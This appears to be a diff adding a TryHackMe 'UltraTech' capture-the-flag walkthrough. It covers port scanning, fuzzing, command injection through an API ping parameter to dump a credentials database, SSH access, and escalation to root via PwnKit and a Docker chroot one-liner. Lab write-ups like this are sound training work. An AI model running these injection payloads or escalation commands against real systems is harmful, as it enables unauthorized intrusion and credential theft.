@@ -1,0 +1,122 @@
+#  UltraTech — TryHackMe Walkthrough
+
+> **Objective:** Get both user and root access by exploiting an API command injection and escalating privileges via `pkexec` (PwnKit) and Docker.
+
+
+## **1 — Reconnaissance**
+
+Run an aggressive Nmap scan to find open ports and services:
+nmap -A <TARGET_IP>
+
+**Findings:**
+
+* Port **8081** → API service
+* Port **31331** → Web service
+
+## **2 — Web Enumeration**
+
+### Port 8081
+
+Visiting `http://<TARGET_IP>:8081/` shows an **API interface**. This is likely being used by the app on port 31331.
+
+### Port 31331
+
+The site on `http://<TARGET_IP>:31331/` has multiple pages.
+
+Run directory brute-force:
+ffuf -u http://<TARGET_IP>:31331/FUZZ -w /usr/share/wordlists/dirb/common.txt
+
+**Results include:**
+
+* `/robots.txt` → contains link to another page
+* `/sitemap.xml` → reveals more endpoints
+
+## **3 — Finding the Login Panel**
+
+From the sitemap, you discover `partners.html`, which contains a **login form**.
+Default creds fail, so focus on the API (port 8081).
+
+
+## **4 — API Discovery**
+
+Run ffuf against the API:
+ffuf -u http://<TARGET_IP>:8081/FUZZ -w /usr/share/wordlists/dirb/common.txt
+
+This reveals:
+
+* `/ping`
+* `/auth`
+
+From the website source code (`api.js`), you see:
+
+* `/ping` checks API availability
+* `/auth` handles login
+
+## **5 — Command Injection**
+
+Access `/ping` directly:
+curl http://<TARGET_IP>:8081/ping?ip=127.0.0.1
+
+Output suggests backend **OS command execution**.
+
+Test injection:
+curl http://<TARGET_IP>:8081/ping?ip=127.0.0.1;id
+
+Success — command injection works.
+
+## **6 — Looting Credentials**
+
+Explore the filesystem and find an SQLite database:
+curl http://<TARGET_IP>:8081/ping?ip=127.0.0.1;cat /path/to/database.sqlite
+
+Dump reveals two users:
+
+* `r00t` (hash)
+* `admin` (hash)
+
+Crack hashes (e.g., with CrackStation).
+`r00t` password found, `admin` fails.
+
+
+## **7 — Gaining Shell Access**
+
+Test creds for SSH and FTP:
+ssh r00t@<TARGET_IP>
+
+`r00t` works → SSH shell obtained.
+
+## **8 — Privilege Escalation (Method 1: PwnKit)**
+
+Check for SUID binaries:
+find / -perm -4000 2>/dev/null
+
+`pkexec` is present.
+
+Since the box is old, it’s likely vulnerable to **PwnKit**:
+
+1. Download exploit from GitHub.
+2. Transfer to target (e.g., via `scp` or hosting with `python3 -m http.server`).
+3. Make executable:
+chmod +x exploit
+
+4. Run exploit → root shell.
+
+## **9 — Privilege Escalation (Method 2: Docker)**
+
+Check processes:
+ps aux | grep root
+
+Docker is running as root.
+
+Use GTFOBins method:
+docker run -v /:/mnt --rm -it bash chroot /mnt bash
+You now have root shell.
+
+## **10 — Root Flag**
+cat /root/private.txt
+
+## **Summary**
+
+* **Foothold:** API `/ping` endpoint vulnerable to OS command injection → grabbed SQLite DB creds → SSH as `r00t`.
+* **Privesc #1:** Exploited `pkexec` with PwnKit → root.
+* **Privesc #2:** Used Docker root privileges → root.
